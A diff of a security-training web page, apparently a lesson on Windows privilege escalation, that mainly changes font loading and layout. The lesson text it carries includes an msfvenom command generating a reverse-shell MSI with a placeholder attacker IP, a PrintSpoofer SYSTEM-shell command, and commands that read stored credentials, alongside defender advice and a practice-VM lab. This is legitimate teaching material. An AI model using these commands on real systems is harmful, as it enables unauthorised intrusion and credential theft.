@@ -32,9 +32,9 @@
 <link rel="apple-touch-icon" href="/icons/apple-touch-icon.png">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<!-- Webfonts load without blocking first paint; the --font-* fallback chains in styles.css carry the page until they arrive (or if they never do). -->
-<link rel="preload" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap" as="style" onload="this.onload=null;this.rel='stylesheet'">
-<noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap"></noscript>
+<!-- Webfonts load without blocking first paint. display=optional: a font that is not ready almost at once is skipped for that page view rather than swapped in mid-read, which moved text (CLS). Cached fonts are used on later pages. -->
+<link rel="preload" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=optional" as="style" onload="this.onload=null;this.rel='stylesheet'">
+<noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=optional"></noscript>
 <link rel="stylesheet" href="/styles.css">
 <script src="/ads.js" defer></script>
 <script type="application/ld+json">
@@ -119,80 +119,94 @@
   </div>
 </header>
 <main id="app" tabindex="-1">
-  <div class="reader-wrap static-reader"><div class="reader-main">
-    <nav class="reader-crumb" aria-label="Breadcrumb"><a href="https://kashsec.com/">KashSec Academy</a> · <a href="https://kashsec.com/lesson/">Learning paths</a> · <a href="https://kashsec.com/lesson/16-advanced/">Path 16 — Advanced Cyber Topics</a> · Windows privilege escalation</nav>
-    <div class="md" id="content"><article><h1>Windows privilege escalation</h1>
+  <div class="reader-wrap static-lesson">
+    <aside class="sidebar" aria-label="Lessons in this path">
+      <div class="sb-head"><span>Path 16: Advanced Cyber Topics</span></div>
+      <ol class="static-sb-list"><li><a href="/lesson/16-advanced/linux-privesc.html">16.1 Linux privilege escalation</a></li><li><a href="/lesson/16-advanced/linux-privesc-tools-deep-dive.html">16.2 Linux privesc tools, deep dive</a></li><li><a href="/lesson/16-advanced/windows-privesc.html" aria-current="page">16.3 Windows privilege escalation</a></li><li><a href="/lesson/16-advanced/windows-privesc-tools-deep-dive.html">16.4 Windows privesc tools, deep dive</a></li><li><a href="/lesson/16-advanced/active-directory.html">16.5 Active Directory attacks</a></li><li><a href="/lesson/16-advanced/kerberos-attacks-deep-dive.html">16.6 Kerberos attacks, deep dive</a></li><li><a href="/lesson/16-advanced/ad-persistence-and-detection.html">16.7 AD persistence &amp; detection</a></li><li><a href="/lesson/16-advanced/cloud-security.html">16.8 Cloud security</a></li><li><a href="/lesson/16-advanced/iam-deep-dive.html">16.9 IAM, deep dive</a></li><li><a href="/lesson/16-advanced/containers-k8s.html">16.10 Containers &amp; Kubernetes</a></li><li><a href="/lesson/16-advanced/kubernetes-attack-paths.html">16.11 Kubernetes attack paths</a></li><li><a href="/lesson/16-advanced/malware-analysis.html">16.12 Malware analysis basics</a></li><li><a href="/lesson/16-advanced/malware-persistence-mechanisms.html">16.13 Malware persistence mechanisms</a></li><li><a href="/lesson/16-advanced/dfir.html">16.14 Digital forensics &amp; IR</a></li><li><a href="/lesson/16-advanced/threat-hunting-fundamentals.html">16.15 Threat hunting fundamentals</a></li><li><a href="/lesson/16-advanced/specialise.html">16.16 Advanced career paths</a></li><li><a href="/lesson/16-advanced/cloud-security-lab.html">16.17 Cloud Security Lab</a></li><li><a href="/lesson/16-advanced/containers-k8s-lab.html">16.18 Containers &amp; Kubernetes Lab</a></li><li><a href="/lesson/16-advanced/devsecops-lab.html">16.19 DevSecOps Lab</a></li><li><a href="/lesson/16-advanced/dfir-lab.html">16.20 Digital Forensics &amp; IR Lab</a></li><li><a href="/lesson/16-advanced/malware-analysis-lab.html">16.21 Malware Analysis Lab</a></li><li><a href="/lesson/16-advanced/practical-linux-privesc-lab.html">16.22 Practical Linux Privilege Escalation Lab</a></li><li><a href="/lesson/16-advanced/purple-teaming-lab.html">16.23 Purple Teaming Lab</a></li><li><a href="/lesson/16-advanced/threat-hunting-lab.html">16.24 Threat Hunting Lab</a></li><li><a href="/lesson/16-advanced/threat-modeling-lab.html">16.25 Threat Modeling Lab</a></li><li><a href="/lesson/16-advanced/windows-privesc-lab.html">16.26 Windows Privilege Escalation Lab</a></li></ol>
+      <p class="static-sb-all"><a href="/lesson/">All paths</a></p>
+    </aside>
+    <div class="reader">
+      <div class="reader-nav-top">
+        <div class="reader-crumb"><a href="/lesson/16-advanced/"><span class="crumb-ico"><svg class="kico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M4 19.5A2.5 2.5 0 0 1 6.5 17H20V3H6.5A2.5 2.5 0 0 0 4 5.5z"/><path d="M6.5 17A2.5 2.5 0 0 0 4 19.5 2.5 2.5 0 0 0 6.5 22H20v-5"/></svg></span>Path 16: Advanced Cyber Topics</a> &nbsp;·&nbsp; Sub-lesson 16.3 &nbsp;·&nbsp; <time datetime="2026-07-26">Updated Jul 26, 2026</time> &nbsp;·&nbsp; <span class="read-time">⏱ ~7 min read</span></div>
+        <div class="reader-actions" data-static-placeholder aria-hidden="true"><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="complete-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg><span>Mark complete</span></button><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="btn-ghost sm mobile-only" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24" width="15" height="15"></svg> Lessons</button></div>
+      </div>
+      <div class="lesson-track" aria-hidden="true">
+        <div class="lt-label"><span>Lesson 3 of 26</span><span class="lt-done">0 done</span></div>
+        <div class="lt-bar"><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg is-current"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span></div>
+      </div>
+      
+      <div class="md" id="content"><article><h1>Windows privilege escalation</h1><nav class="toc" aria-label="On this page"><details><summary class="toc-title">On this page<span aria-hidden="true">⌄</span></summary><ul><li><a href="#the-systematic-enumeration-first-approach-windows-edition">The systematic enumeration-first approach, Windows edition</a></li><li><a href="#the-main-windows-privesc-vectors">The main Windows privesc vectors</a></li><li><a href="#a-systematic-windows-privesc-checklist">A systematic Windows privesc checklist</a></li><li><a href="#the-defender-s-view">The defender's view</a></li><li><a href="#lab-windows-privesc-practice">🧪 Lab — Windows privesc practice</a></li></ul></details></nav><script>if(matchMedia("(min-width:901px)").matches)document.currentScript.previousElementSibling.firstElementChild.open=true</script>
 <p>Windows privesc shares the same enumeration-first philosophy as Linux (previous lesson) but with an entirely different set of mechanisms — services, registry keys, tokens, and scheduled tasks replace SUID bits and cron jobs.</p>
-<h2>The systematic enumeration-first approach, Windows edition</h2>
-<pre><code class="language-powershell"># WinPEAS — the Windows sibling of LinPEAS, same philosophy:
+<h2 id="the-systematic-enumeration-first-approach-windows-edition">The systematic enumeration-first approach, Windows edition</h2>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">powershell</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-powershell"># WinPEAS — the Windows sibling of LinPEAS, same philosophy:
 # Download and run winPEAS.exe (or the .bat version) on the target
 .\winPEASx64.exe
-</code></pre>
-<pre><code class="language-powershell"># Manual situational awareness, echoing Path 14.6's Windows commands:
+</code></pre></div>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">powershell</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-powershell"># Manual situational awareness, echoing Path 14.6's Windows commands:
 whoami /all
 systeminfo
 net user
 net localgroup administrators
-</code></pre>
+</code></pre></div>
 <p><code>whoami /all</code> is particularly valuable — it shows your current <strong>privileges and group memberships</strong>, several of which directly enable specific escalation techniques covered below.</p>
-<h2>The main Windows privesc vectors</h2>
+<h2 id="the-main-windows-privesc-vectors">The main Windows privesc vectors</h2>
 <h3>1. Unquoted service paths</h3>
 <p>If a Windows service's executable path contains spaces and <strong>isn't wrapped in quotes</strong>, Windows tries each space-separated segment as a potential executable, in order — letting an attacker plant a malicious executable earlier in that search path.</p>
-<pre><code>Vulnerable service path: C:\Program Files\My App\service.exe
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">code</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code>Vulnerable service path: C:\Program Files\My App\service.exe
 (unquoted — Windows will try, in order:)
   C:\Program.exe
   C:\Program Files\My.exe
   C:\Program Files\My App\service.exe   (the intended one)
-</code></pre>
-<pre><code class="language-powershell"># Find services with unquoted paths containing spaces:
+</code></pre></div>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">powershell</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-powershell"># Find services with unquoted paths containing spaces:
 wmic service get name,displayname,pathname,startmode | findstr /i /v "C:\Windows" | findstr /i /v """
 
 # If C:\Program Files\ is writable and the service runs as SYSTEM,
 # planting a malicious Program.exe there and restarting the service
 # (or waiting for a reboot) executes it with SYSTEM privileges.
-</code></pre>
+</code></pre></div>
 <h3>2. Weak service permissions</h3>
 <p>Even with a properly quoted path, if the <strong>service binary itself</strong>, or the service's configuration, is writable by a lower-privileged user:</p>
-<pre><code class="language-powershell"># Check service binary permissions with accesschk (Sysinternals):
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">powershell</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-powershell"># Check service binary permissions with accesschk (Sysinternals):
 accesschk.exe -uwcqv "Authenticated Users" *
 
 # If you can modify a SYSTEM-running service's binary directly,
 # replace it with a malicious payload, then restart the service.
-</code></pre>
+</code></pre></div>
 <h3>3. AlwaysInstallElevated — an MSI installer misconfiguration</h3>
 <p>If two specific registry keys are both set to <code>1</code>, <strong>any</strong> user can install an MSI package with SYSTEM privileges, regardless of their normal permission level:</p>
-<pre><code class="language-powershell">reg query HKCU\Software\Policies\Microsoft\Windows\Installer
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">powershell</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-powershell">reg query HKCU\Software\Policies\Microsoft\Windows\Installer
 reg query HKLM\Software\Policies\Microsoft\Windows\Installer
 # Both showing "AlwaysInstallElevated = 1" means this technique works
-</code></pre>
-<pre><code class="language-bash"># Generate a malicious MSI payload with msfvenom (part of Metasploit, Path 14.5):
+</code></pre></div>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash"># Generate a malicious MSI payload with msfvenom (part of Metasploit, Path 14.5):
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=YOUR_IP LPORT=4444 -f msi -o malicious.msi
-</code></pre>
-<pre><code class="language-powershell"># Then, on the target, simply install it — no admin rights needed if
+</code></pre></div>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">powershell</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-powershell"># Then, on the target, simply install it — no admin rights needed if
 # both registry keys are set:
 msiexec /quiet /qn /i malicious.msi
-</code></pre>
+</code></pre></div>
 <h3>4. Scheduled tasks running with elevated privileges</h3>
 <p>Directly analogous to Linux cron jobs (previous lesson):</p>
-<pre><code class="language-powershell">schtasks /query /fo LIST /v
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">powershell</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-powershell">schtasks /query /fo LIST /v
 
 # If a SYSTEM-running scheduled task executes a script writable
 # by a lower-privileged user, the same technique applies:
 # modify the script, wait for the task to fire.
-</code></pre>
+</code></pre></div>
 <h3>5. Token impersonation — Potato-family exploits</h3>
 <p>Windows uses <strong>access tokens</strong> to represent a user's identity and privileges for a running process. Certain services running with the <code>SeImpersonatePrivilege</code> token privilege (common for service accounts) can be tricked into handing over a SYSTEM-level token via a family of well-documented exploits known as the <strong>"Potato" attacks</strong> (JuicyPotato, RoguePotato, PrintSpoofer, and successors):</p>
-<pre><code class="language-powershell"># Check if your current token has SeImpersonatePrivilege:
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">powershell</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-powershell"># Check if your current token has SeImpersonatePrivilege:
 whoami /priv
 
 # If present, tools like PrintSpoofer can leverage it directly:
 PrintSpoofer.exe -i -c cmd
 # This spawns a SYSTEM-level command prompt
-</code></pre>
+</code></pre></div>
 <p>This vector has been a persistent theme in Windows privesc for years — new "Potato" variants emerge as Microsoft patches previous ones, making it a genuinely active area worth following as you specialise further.</p>
 <h3>6. Credentials in unexpected places</h3>
 <p>Directly analogous to Linux — search broadly:</p>
-<pre><code class="language-powershell"># PowerShell history often contains typed passwords:
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">powershell</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-powershell"># PowerShell history often contains typed passwords:
 type $env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
 
 # Unattended installation files sometimes contain plaintext credentials:
@@ -200,19 +214,19 @@ dir /s /b unattend.xml sysprep.inf sysprep.xml 2&gt;nul
 
 # Registry-stored credentials (e.g., for auto-login):
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
-</code></pre>
+</code></pre></div>
 <h3>7. DLL hijacking — the Windows equivalent of PATH hijacking</h3>
 <p>Directly analogous to Linux's PATH hijacking (previous lesson), Windows applications often load DLLs by name without specifying a full path, following a defined <strong>search order</strong> that checks the application's own directory before checking trusted system directories. If an attacker can write a malicious DLL with the exact expected name into a directory earlier in that search order — often the application's own working directory, if it's writable — the application loads the attacker's code instead of the legitimate library the next time it runs:</p>
-<pre><code class="language-powershell"># A tool like Sysinternals' Process Monitor (procmon) can reveal exactly
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">powershell</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-powershell"># A tool like Sysinternals' Process Monitor (procmon) can reveal exactly
 # which DLLs a privileged process attempts to load and from where,
 # surfacing missing-DLL or wrong-order-search opportunities:
 procmon.exe /AcceptEula
-</code></pre>
+</code></pre></div>
 <p>Finding a legitimate application that's missing an expected DLL, running with elevated privileges, and writable by a lower-privileged user in its load path is a classic, high-value discovery — exactly the kind of finding the LOLBAS reference below catalogues extensively.</p>
-<h2>A systematic Windows privesc checklist</h2>
+<h2 id="a-systematic-windows-privesc-checklist">A systematic Windows privesc checklist</h2>
 <h3>8. Registry AutoRuns and startup persistence as an escalation clue</h3>
 <p>Beyond the credential-hunting registry check above, worth a dedicated look: entries in <code>HKLM\...\Run</code> and startup folders reveal what executes automatically at boot or logon, often <em>as SYSTEM</em> or as a specific service account. If any of those startup entries point to a script or executable writable by a lower-privileged user, replacing it achieves the same "wait for it to run with elevated privileges" outcome as the cron/scheduled-task techniques above — Sysinternals' <strong>Autoruns</strong> tool is the standard way to enumerate every such entry on a system in one pass rather than checking each registry location manually.</p>
-<h2>The defender's view</h2>
+<h2 id="the-defender-s-view">The defender's view</h2>
 <ul>
 <li><strong>Quote all service paths</strong> containing spaces.</li>
 <li><strong>Audit service and binary permissions</strong> — services running as SYSTEM shouldn't have writable binaries/configs for lower-privileged users.</li>
@@ -221,8 +235,8 @@ procmon.exe /AcceptEula
 <li><strong>Never leave credentials</strong> in unattended install files, registry auto-login keys, or scripts — use proper secrets management (Windows Credential Manager, or enterprise secrets vaults).</li>
 <li><strong>Restrict <code>SeImpersonatePrivilege</code></strong> to only the specific service accounts that genuinely require it.</li>
 </ul>
-<h2>🧪 Lab — Windows privesc practice</h2>
-<pre><code class="language-powershell"># On a Windows practice VM (many free vulnerable Windows VMs exist on
+<h2 id="lab-windows-privesc-practice">🧪 Lab — Windows privesc practice</h2>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">powershell</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-powershell"># On a Windows practice VM (many free vulnerable Windows VMs exist on
 # TryHackMe/HackTheBox specifically tagged for privesc practice):
 
 # 1. Download and run WinPEAS, review output methodically:
@@ -237,17 +251,17 @@ whoami /priv
 
 # 4. Check for unquoted service paths:
 wmic service get name,pathname,startmode | findstr /i /v "C:\Windows"
-</code></pre>
+</code></pre></div>
 <p>Work through at least one TryHackMe or HackTheBox Windows privesc room, deliberately identifying the specific vector before consulting a walkthrough — the pattern-recognition muscle matters more than memorising any single technique.</p>
 <p><code>whoami /priv</code> shows your current token has <code>SeImpersonatePrivilege</code> enabled. Which well-known family of exploits does this specifically enable, and what's the general mechanism?</p>
-<details><summary>Show answer</summary>The <strong>"Potato" family</strong> of exploits (JuicyPotato, RoguePotato, PrintSpoofer, and successors). These tools trick a privileged Windows service or component (often via a coerced NTLM authentication or a local RPC/COM interaction) into handing over a <strong>SYSTEM-level access token</strong> to the process holding <code>SeImpersonatePrivilege</code>, effectively letting a service-account-level foothold escalate directly to full SYSTEM privileges without needing to exploit a separate memory-corruption vulnerability at all.</details><h2>Key terms</h2>
+<details><summary>Show answer</summary>The <strong>"Potato" family</strong> of exploits (JuicyPotato, RoguePotato, PrintSpoofer, and successors). These tools trick a privileged Windows service or component (often via a coerced NTLM authentication or a local RPC/COM interaction) into handing over a <strong>SYSTEM-level access token</strong> to the process holding <code>SeImpersonatePrivilege</code>, effectively letting a service-account-level foothold escalate directly to full SYSTEM privileges without needing to exploit a separate memory-corruption vulnerability at all.</details><h2 id="key-terms">Key terms</h2>
 <ul>
 <li><strong>WinPEAS</strong> — the Windows-specific automated privesc enumeration script.</li>
 <li><strong>Unquoted service path</strong> — a vulnerable service configuration allowing binary planting via ambiguous path parsing.</li>
 <li><strong>AlwaysInstallElevated</strong> — a registry misconfiguration allowing any user to install MSI packages with SYSTEM privileges.</li>
 <li><strong>Access token / SeImpersonatePrivilege</strong> — Windows's identity/privilege representation and the specific privilege enabling Potato-family exploits.</li>
 </ul>
-<h2>Recap</h2>
+<h2 id="recap">Recap</h2>
 <ul>
 <li>Windows privesc mirrors Linux's enumeration-first philosophy with entirely different mechanisms — services, registry, tokens, scheduled tasks.</li>
 <li>Unquoted service paths, weak service permissions, AlwaysInstallElevated, and Potato-family token exploits are the main vectors.</li>
@@ -264,7 +278,8 @@ wmic service get name,pathname,startmode | findstr /i /v "C:\Windows"
 </ul>
 <p><strong>Next up →</strong> <a href="/lesson/16-advanced/windows-privesc-tools-deep-dive.html">Windows privilege escalation tools, deep dive</a></p>
 <nav class="pager"><a href="/lesson/16-advanced/linux-privesc-tools-deep-dive.html">← Linux privesc tools, deep dive</a><a href="/lesson/16-advanced/windows-privesc-tools-deep-dive.html">Windows privesc tools, deep dive →</a></nav></article></div>
-  </div></div>
+    </div>
+  </div>
 </main>
 <footer class="footer">
   <div class="foot-top">
